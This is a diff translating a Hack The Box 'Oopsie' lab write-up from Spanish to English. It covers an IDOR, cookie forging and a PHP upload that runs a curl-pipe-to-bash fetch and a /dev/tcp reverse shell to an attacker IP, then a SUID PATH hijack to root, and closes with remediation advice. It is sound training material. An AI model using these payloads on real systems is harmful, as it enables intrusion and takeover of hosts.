@@ -1,38 +1,38 @@
 # Oopsie — Hack The Box
 
-| Campo | Valor |
+| Field | Value |
 |-------|-------|
-| Plataforma | Hack The Box |
-| Sistema operativo | Linux (Ubuntu) |
-| Dificultad | Very Easy |
-| Categoría | Starting Point (Tier 2) |
+| Platform | Hack The Box |
+| Operating system | Linux (Ubuntu) |
+| Difficulty | Very Easy |
+| Category | Starting Point (Tier 2) |
 | IP | 10.129.72.252 |
-| Técnicas | IDOR, manipulación de cookies, file upload → RCE, PATH hijacking en binario SUID |
-| Autor del writeup | Samuel Sarmiento |
+| Techniques | IDOR, cookie tampering, file upload → RCE, PATH hijacking on SUID binary |
+| Writeup author | Samuel Sarmiento |
 
 ---
 
-## Resumen ejecutivo
+## Executive summary
 
-La aplicación web *MegaCorp Automotive* expone un panel de login accesible como invitado y un control de acceso roto (**Broken Access Control**). A través de un **IDOR** se enumeran las cuentas del sistema y se obtiene el identificador del administrador; falsificando las **cookies** de sesión se accede al panel de administración, que permite **subir archivos sin validación**. Con ello se consigue ejecución remota de código y una reverse shell como `www-data`. Dentro del sistema se encuentran credenciales en texto plano en `db.php`, que dan acceso SSH como `robert`. Finalmente, un **binario SUID** (`bugtracker`) que invoca `cat` sin ruta absoluta permite un **secuestro de PATH** y la escalada a `root`.
+The *MegaCorp Automotive* web application exposes a login panel accessible as a guest and a **Broken Access Control** flaw. Through an **IDOR** the system accounts are enumerated and the administrator's identifier is obtained; by forging the session **cookies**, the admin panel is reached, which allows **unvalidated file uploads**. This yields remote code execution and a reverse shell as `www-data`. Inside the host, plaintext credentials are found in `db.php`, granting SSH access as `robert`. Finally, a **SUID binary** (`bugtracker`) that invokes `cat` without an absolute path enables a **PATH hijack** and escalation to `root`.
 
-**Cadena de ataque:** `Recon → IDOR → Cookie forging → File upload RCE → www-data → db.php (robert) → PATH hijack SUID → root`
+**Attack chain:** `Recon → IDOR → Cookie forging → File upload RCE → www-data → db.php (robert) → PATH hijack SUID → root`
 
 ---
 
-## 1. Reconocimiento
+## 1. Reconnaissance
 
-### 1.1 Conexión a la VPN
+### 1.1 VPN connection
 
 ```bash
 sudo openvpn Oopsie.ovpn
-ip a            # verificar la interfaz tun0 y la conectividad
+ip a            # verify the tun0 interface and connectivity
 ```
 
-### 1.2 Escaneo de puertos
+### 1.2 Port scan
 
 ```bash
-sudo nmap -privileged -sV -sC -oN escaneo_oopsie.txt 10.129.72.252
+sudo nmap -privileged -sV -sC -oN oopsie_scan.txt 10.129.72.252
 ```
 
 ```
@@ -44,98 +44,98 @@ PORT   STATE SERVICE VERSION
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
-| Puerto | Servicio | Versión |
-|--------|----------|---------|
+| Port | Service | Version |
+|------|---------|---------|
 | 22 | SSH | OpenSSH 7.6p1 |
 | 80 | HTTP | Apache 2.4.29 |
 
-### 1.3 Enumeración web
+### 1.3 Web enumeration
 
-El puerto 80 sirve el sitio de *MegaCorp Automotive*. Interceptando el tráfico con **Burp Suite** + **FoxyProxy** se descubre la ruta de login `/cdn-cgi/login`.
+Port 80 serves the *MegaCorp Automotive* site. Intercepting traffic with **Burp Suite** + **FoxyProxy** reveals the login path `/cdn-cgi/login`.
 
-![Sitio MegaCorp Automotive](img/01-web-megacorp.png)
+![MegaCorp Automotive site](img/01-web-megacorp.png)
 
-En el login existe la opción de entrar como **invitado** (`/cdn-cgi/login/?guest=true`), que valida la sesión sin contraseña.
+The login offers a **guest** option (`/cdn-cgi/login/?guest=true`) that validates the session without a password.
 
 ---
 
-## 2. Explotación — Acceso inicial
+## 2. Exploitation — Initial access
 
 ### 2.1 Broken Access Control: IDOR (CWE-639)
 
-**Qué es:** una referencia directa a objeto insegura permite acceder a datos de otros usuarios cambiando un identificador manejado por el cliente.
+**What it is:** an insecure direct object reference lets you access other users' data by changing a client-controlled identifier.
 
-Ya dentro como invitado, el panel de cuentas usa un parámetro `id` en la URL:
+Once logged in as guest, the accounts panel uses an `id` parameter in the URL:
 
 ```
 http://10.129.72.252/cdn-cgi/login/admin.php?content=accounts&id=2
 ```
 
-El `id=2` corresponde al propio invitado (Access ID `2233`).
+`id=2` corresponds to the guest itself (Access ID `2233`).
 
-![Cuenta del invitado vía IDOR](img/02-idor-guest.png)
+![Guest account via IDOR](img/02-idor-guest.png)
 
-Iterando el valor del parámetro se enumeran otras cuentas. Con `id=1` se obtiene la del **administrador** (Access ID `34322`):
+Iterating the parameter enumerates other accounts. `id=1` returns the **administrator** account (Access ID `34322`):
 
-![Cuenta de administrador vía IDOR](img/03-idor-admin.png)
+![Admin account via IDOR](img/03-idor-admin.png)
 
-| id | Usuario | Access ID | Correo |
-|----|---------|-----------|--------|
+| id | User | Access ID | Email |
+|----|------|-----------|-------|
 | 1 | admin | 34322 | admin@megacorp.com |
 | 2 | guest | 2233 | guest@megacorp.com |
 | 4 | john | 8832 | john@tafcz.co.uk |
 
-### 2.2 Falsificación de cookies
+### 2.2 Cookie forging
 
-El acceso al panel depende de las cookies `role` y `user`, no de una sesión validada en el servidor. Se modifican con el Access ID del administrador:
+Access to the panel depends on the `role` and `user` cookies, not on a server-validated session. They are changed using the administrator's Access ID:
 
 ```
 role=admin
 user=34322
 ```
 
-![Cookies modificadas a admin](img/04-cookies-admin.png)
+![Cookies tampered to admin](img/04-cookies-admin.png)
 
-Con esas cookies se accede al panel de administración, que incluye la sección **Uploads**.
+With those cookies, the admin panel — including the **Uploads** section — becomes reachable.
 
 ### 2.3 File upload → RCE (CWE-434)
 
-El formulario de subida no valida la extensión ni el tipo de archivo, por lo que se sube un `.php`. Primero se prueba un archivo inocuo para confirmar que Apache ejecuta el PHP subido y la ruta donde queda (`/uploads/`):
+The upload form validates neither the extension nor the file type, so a `.php` file can be uploaded. A harmless file is uploaded first to confirm that Apache executes the uploaded PHP and to learn where it lands (`/uploads/`):
 
-![Archivo subido correctamente](img/05-upload-ok.png)
+![File uploaded successfully](img/05-upload-ok.png)
 
-Confirmado esto, se sube un `pandas.php` que descarga y ejecuta un script desde nuestra máquina:
+Confirmed, a `pandas.php` is uploaded that downloads and executes a script from our machine:
 
 ```php
 <?php system('curl http://10.10.15.252:8000/img | bash'); ?>
 ```
 
-El archivo `img` contiene la reverse shell:
+The `img` file holds the reverse shell:
 
 ```bash
 /bin/bash -i >& /dev/tcp/10.10.15.252/9001 0>&1
 ```
 
-En paralelo se levantan el servidor que sirve `img` y el listener:
+In parallel, the file server and the listener are started:
 
 ```bash
-python3 -m http.server 8000      # sirve el archivo 'img'
-nc -lvnp 9001                    # recibe la reverse shell
+python3 -m http.server 8000      # serves the 'img' file
+nc -lvnp 9001                    # catches the reverse shell
 ```
 
-Al visitar `http://10.129.72.252/uploads/pandas.php` se obtiene shell como `www-data`:
+Visiting `http://10.129.72.252/uploads/pandas.php` returns a shell as `www-data`:
 
-![Reverse shell como www-data](img/06-revshell-www-data.png)
+![Reverse shell as www-data](img/06-revshell-www-data.png)
 
-> Nota: hubo que reenviar el `pandas.php` tras un primer intento fallido en el que el servidor no recibió la conexión.
+> Note: `pandas.php` had to be re-sent after a first failed attempt where the server received no connection.
 
 ---
 
-## 3. Post-explotación / Movimiento lateral
+## 3. Post-exploitation / Lateral movement
 
-Dentro de `/var/www/html/cdn-cgi/login/` se encuentra `db.php` con credenciales de base de datos en texto plano:
+Inside `/var/www/html/cdn-cgi/login/`, the file `db.php` holds plaintext database credentials:
 
-![db.php con credenciales (censuradas)](img/09-dbphp-censored.png)
+![db.php with credentials (redacted)](img/09-dbphp-censored.png)
 
 ```php
 <?php
@@ -143,28 +143,28 @@ $conn = mysqli_connect('localhost','robert','**********','garage');
 ?>
 ```
 
-Esa contraseña se reutiliza para acceder por SSH como `robert`:
+That password is reused to log in over SSH as `robert`:
 
 ```bash
 ssh robert@10.129.72.252
 ```
 
-**User flag** (`/home/robert/user.txt`): `***censurada***`
+**User flag** (`/home/robert/user.txt`): `***redacted***`
 
 ---
 
-## 4. Escalada de privilegios — PATH hijacking (CWE-426)
+## 4. Privilege escalation — PATH hijacking (CWE-426)
 
-Se buscan binarios asociados al grupo `bugtracker`:
+Search for binaries owned by the `bugtracker` group:
 
 ```bash
 find / -group bugtracker 2>/dev/null
 # /usr/bin/bugtracker
 ```
 
-![Binario bugtracker](img/07-find-bugtracker.png)
+![bugtracker binary](img/07-find-bugtracker.png)
 
-`bugtracker` es un binario **SUID** (se ejecuta con privilegios de root) que internamente llama a `cat` **sin ruta absoluta**. Esto permite un secuestro de PATH: se crea un `cat` falso en un directorio que colocamos primero en el `PATH`.
+`bugtracker` is a **SUID** binary (runs with root privileges) that internally calls `cat` **without an absolute path**. This enables a PATH hijack: we create a fake `cat` in a directory placed first in `PATH`.
 
 ```bash
 cd /tmp
@@ -174,32 +174,32 @@ export PATH=/tmp:$PATH
 /usr/bin/bugtracker
 ```
 
-Al pedir el *Bug ID*, el binario ejecuta nuestro `cat` falso con privilegios de root, abriendo una shell como `root`.
+When prompted for the *Bug ID*, the binary runs our fake `cat` with root privileges, spawning a shell as `root`.
 
 ![PATH hijacking](img/08-path-hijack.png)
 
-**Root flag** (`/root/root.txt`): `***censurada***`
+**Root flag** (`/root/root.txt`): `***redacted***`
 
 ---
 
-## 5. Remediación
+## 5. Remediation
 
-| Vulnerabilidad | Severidad | Recomendación |
+| Vulnerability | Severity | Recommendation |
 |----------------|-----------|---------------|
-| IDOR en `admin.php` | Alta | Validar la autorización en el servidor por cada petición; no exponer identificadores directos. |
-| Cookies de rol confiables | Crítica | Gestionar la sesión en el servidor; firmar/cifrar las cookies y no derivar privilegios de valores manipulables por el cliente. |
-| Subida de archivos sin validar | Crítica | Validar extensión y MIME, renombrar, guardar fuera del webroot y evitar ejecución en `/uploads`. |
-| Credenciales en texto plano en `db.php` | Alta | Usar variables de entorno o un gestor de secretos; restringir permisos del archivo. |
-| SUID `bugtracker` con `cat` relativo | Crítica | Invocar binarios con ruta absoluta; revisar la necesidad del bit SUID. |
+| IDOR in `admin.php` | High | Enforce authorization server-side on every request; do not expose direct identifiers. |
+| Trusted role cookies | Critical | Manage sessions server-side; sign/encrypt cookies and never derive privileges from client-tamperable values. |
+| Unvalidated file upload | Critical | Validate extension and MIME, rename files, store outside the webroot and disable execution in `/uploads`. |
+| Plaintext credentials in `db.php` | High | Use environment variables or a secrets manager; restrict file permissions. |
+| SUID `bugtracker` with relative `cat` | Critical | Call binaries with absolute paths; review whether the SUID bit is needed. |
 
 ---
 
-## 6. Lecciones aprendidas
+## 6. Lessons learned
 
-- Un control de acceso basado en cookies del cliente es trivial de saltar; la autorización debe vivir en el servidor.
-- El `PATH hijacking` es un vector clásico cuando un binario privilegiado llama a comandos sin ruta absoluta (ver [GTFOBins](https://gtfobins.github.io/)).
+- Access control based on client-side cookies is trivial to bypass; authorization must live on the server.
+- PATH hijacking is a classic vector when a privileged binary calls commands without an absolute path (see [GTFOBins](https://gtfobins.github.io/)).
 
-## Referencias
+## References
 
 - [GTFOBins](https://gtfobins.github.io/)
 - [HackTricks — Linux Privilege Escalation](https://book.hacktricks.wiki/)
